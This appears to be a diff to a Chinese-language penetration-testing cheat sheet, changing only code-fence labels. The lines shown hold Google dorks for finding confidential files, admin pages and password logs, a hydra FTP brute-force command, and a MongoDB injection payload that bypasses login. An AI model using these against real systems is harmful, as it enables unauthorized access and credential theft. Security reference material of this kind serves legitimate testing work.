@@ -58,7 +58,7 @@ python3 spoofy.py -d cyberbotic.io
 
 **常用Dork组合**:
 
-```
+```text
 site:target.com filetype:pdf intitle:confidential
 site:target.com inurl:admin
 filetype:log "password" site:target.com
@@ -299,7 +299,7 @@ hydra -L user.txt -P pass.txt ftp://{target_ip} -t 4
 
 **MongoDB示例**:
 
-```
+```text
 # 绕过登录
 user[$ne]=xxxx&pass[$ne]=yyyy
 
